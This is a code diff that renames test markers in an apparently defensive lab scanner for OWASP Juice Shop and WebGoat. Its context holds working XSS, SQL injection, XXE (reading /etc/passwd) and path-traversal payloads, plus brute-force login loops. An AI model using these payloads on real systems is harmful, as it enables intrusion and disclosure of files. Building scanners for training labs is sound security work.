@@ -34,7 +34,7 @@ def check_lab(tools, pages: list[dict], plan: list[str]) -> list[Finding]:
     base = "/".join(origin)
     if lab == "juice-shop" and "reflected_xss" in plan:
         # [TN2 - XSS] Reflected/DOM XSS Juice Shop: Chromium THỰC THI marker alert duy nhất (không chỉ phản chiếu chuỗi).
-        marker = "sentinel-" + uuid.uuid4().hex
+        marker = "truoli-" + uuid.uuid4().hex
         payload = f'<img src=x onerror="alert(\'{marker}\')">'
         if settings.browser_scan_enabled:
             try:
@@ -72,7 +72,7 @@ def check_lab(tools, pages: list[dict], plan: list[str]) -> list[Finding]:
         return findings
     if lab == "juice-shop":
         url = base + "/rest/products/search"
-        baseline = tools.request(url, params={"q": "sentinel-no-match"})
+        baseline = tools.request(url, params={"q": "truoli-no-match"})
         injected = tools.request(url, params={"q": "'"})
         signature = SQL_ERROR.search(injected["body"])
         if baseline["status"] == 200 and signature and not SQL_ERROR.search(baseline["body"]):
@@ -80,8 +80,8 @@ def check_lab(tools, pages: list[dict], plan: list[str]) -> list[Finding]:
         else:
             # SQLite có thể chấp nhận một dấu nháy đơn qua các biểu thức chuỗi liền kề.
             # Xác nhận thay đổi logic truy vấn bằng cặp điều kiện đúng/sai, chỉ đếm số sản phẩm.
-            true_result = tools.request(url, params={"q": "sentinel-no-match')) OR 1=1-- "})
-            false_result = tools.request(url, params={"q": "sentinel-no-match')) OR 1=2-- "})
+            true_result = tools.request(url, params={"q": "truoli-no-match')) OR 1=1-- "})
+            false_result = tools.request(url, params={"q": "truoli-no-match')) OR 1=2-- "})
             try:
                 counts = []
                 for response in (baseline, true_result, false_result):
@@ -95,8 +95,8 @@ def check_lab(tools, pages: list[dict], plan: list[str]) -> list[Finding]:
                 pass
     elif lab == "webgoat":
         url = base + "/WebGoat/SqlInjection/attack8"
-        baseline = tools.request(url, "POST", data={"name": "sentinel-no-match", "auth_tan": "sentinel-no-match"})
-        injected = tools.request(url, "POST", data={"name": "' OR '1'='1' -- ", "auth_tan": "sentinel-no-match"})
+        baseline = tools.request(url, "POST", data={"name": "truoli-no-match", "auth_tan": "truoli-no-match"})
+        injected = tools.request(url, "POST", data={"name": "' OR '1'='1' -- ", "auth_tan": "truoli-no-match"})
         try:
             before, after = json.loads(baseline["body"]), json.loads(injected["body"])
         except (ValueError, TypeError):
@@ -112,7 +112,7 @@ def check_lab(tools, pages: list[dict], plan: list[str]) -> list[Finding]:
 def _webgoat_stored_xss(tools, base: str) -> list[Finding]:
     """Bài Stored XSS của WebGoat: đăng một bình luận, rồi đọc lại ở một request độc lập."""
     url = base + "/WebGoat/CrossSiteScriptingStored/stored-xss"
-    marker = "sentinel-" + uuid.uuid4().hex
+    marker = "truoli-" + uuid.uuid4().hex
     payload = f"<script>webgoat.customjs.phoneHome();/*{marker}*/</script>"
     posted = tools.request(url, "POST", data=json.dumps({"text": payload}), headers={"Content-Type": "application/json"})
     if posted["status"] != 200:
@@ -164,9 +164,9 @@ def _webgoat_idor(tools, base: str) -> list[Finding]:
 def _juice_shop_stored_xss(tools, base: str) -> list[Finding]:
     """Stored XSS trên Juice Shop: đăng một đánh giá sản phẩm, rồi đọc lại ở một request độc lập."""
     url = base + "/rest/products/1/reviews"
-    marker = "sentinel-" + uuid.uuid4().hex
+    marker = "truoli-" + uuid.uuid4().hex
     payload = f"<iframe src=\"javascript:alert('{marker}')\"></iframe>"
-    posted = tools.request(url, "PUT", data=json.dumps({"message": payload, "author": "sentinel@local.lab"}), headers={"Content-Type": "application/json"})
+    posted = tools.request(url, "PUT", data=json.dumps({"message": payload, "author": "truoli@local.lab"}), headers={"Content-Type": "application/json"})
     if posted["status"] != 201:
         return []
     # Đọc lại độc lập: marker và thẻ có khả năng chạy script phải còn tồn tại ở phản hồi sau.
@@ -235,7 +235,7 @@ def lab_misconfig_checks(tools, pages: list[dict]) -> list[Finding]:
 # Open Redirect ghim theo lab: Juice Shop bảo vệ /redirect bằng allowlist (chỉ cho
 # phép URL chứa một địa chỉ hợp lệ). Lỗ hổng là allowlist dùng phép "chứa chuỗi",
 # nên nhúng một URL hợp lệ vào query của URL ngoài sẽ vượt qua được.
-_OR_EVIL_HOST = "sentinel-redirect.test"
+_OR_EVIL_HOST = "truoli-redirect.test"
 _OR_ALLOWLISTED = "https://github.com/juice-shop/juice-shop"
 
 
@@ -289,7 +289,7 @@ def _juice_shop_xxe(tools, base: str) -> list[Finding]:
     Dù endpoint trả HTTP 410 (deprecated), nội dung tệp vẫn lọt vào phản hồi lỗi."""
     payload = ('<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM '
                '"file:///etc/passwd">]><foo>&xxe;</foo>')
-    benign = '<?xml version="1.0"?><foo>sentinel-benign</foo>'
+    benign = '<?xml version="1.0"?><foo>truoli-benign</foo>'
     base_resp = tools.client.post(base + "/file-upload", files={"file": ("b.xml", benign, "application/xml")})
     inj_resp = tools.client.post(base + "/file-upload", files={"file": ("p.xml", payload, "application/xml")})
     if _PASSWD_SIG.search(inj_resp.text) and not _PASSWD_SIG.search(base_resp.text):
@@ -307,9 +307,9 @@ def _webgoat_path_traversal(tools, base: str) -> list[Finding]:
     công; đầu vào lành tính chỉ 'Profile has been updated' (không lộ đường dẫn)."""
     tools.request(base + "/WebGoat/PathTraversal.lesson")  # khởi tạo bài học trong phiên
     url = base + "/WebGoat/PathTraversal/profile-upload"
-    img = ("avatar.jpg", b"sentinel-image-bytes", "image/jpeg")
-    benign = tools.client.post(url, files={"uploadedFile": img}, data={"fullName": "sentinel-benign"})
-    injected = tools.client.post(url, files={"uploadedFile": img}, data={"fullName": "../../sentinel-traversal"})
+    img = ("avatar.jpg", b"truoli-image-bytes", "image/jpeg")
+    benign = tools.client.post(url, files={"uploadedFile": img}, data={"fullName": "truoli-benign"})
+    injected = tools.client.post(url, files={"uploadedFile": img}, data={"fullName": "../../truoli-traversal"})
     disclosed = re.search(r"directory\(|/home/", injected.text)
     if disclosed and not re.search(r"directory\(|/home/", benign.text):
         return [Finding(
@@ -327,7 +327,7 @@ def _webgoat_xxe(tools, base: str) -> list[Finding]:
     url = base + "/WebGoat/xxe/simple"
     payload = ('<?xml version="1.0"?><!DOCTYPE user [<!ENTITY xxe SYSTEM '
                '"file:///etc/passwd">]><comment><text>&xxe;</text></comment>')
-    benign = '<?xml version="1.0"?><comment><text>sentinel-benign</text></comment>'
+    benign = '<?xml version="1.0"?><comment><text>truoli-benign</text></comment>'
     inj = tools.request(url, "POST", data=payload, headers={"Content-Type": "application/xml"})
     base_resp = tools.request(url, "POST", data=benign, headers={"Content-Type": "application/xml"})
     inj_ok = "Congratulations" in inj.get("body", "") or '"lessonCompleted" : true' in inj.get("body", "")
@@ -380,7 +380,7 @@ def _webgoat_auth_failures(tools, base: str) -> list[Finding]:
     url = base + "/WebGoat/login"
     failures = 0
     for index in range(AUTH_FAILURE_ATTEMPTS):
-        response = tools.request(url, "POST", data={"username": f"sentinel-nouser-{index}", "password": "sentinel-wrong"})
+        response = tools.request(url, "POST", data={"username": f"truoli-nouser-{index}", "password": "truoli-wrong"})
         final = response.get("url", "")
         locked = response["status"] in (429, 423) or "too many" in response.get("body", "").lower()
         if locked:
@@ -413,7 +413,7 @@ def _juice_shop_auth_failures(tools, base: str) -> list[Finding]:
     statuses = []
     for index in range(AUTH_FAILURE_ATTEMPTS):
         response = tools.request(url, "POST",
-                                 data=json.dumps({"email": f"sentinel-nouser-{index}@local.lab", "password": "sentinel-wrong"}),
+                                 data=json.dumps({"email": f"truoli-nouser-{index}@local.lab", "password": "truoli-wrong"}),
                                  headers={"Content-Type": "application/json"})
         statuses.append(response["status"])
     # Xác nhận đây đúng là endpoint xác thực (credential sai bị từ chối) trước khi
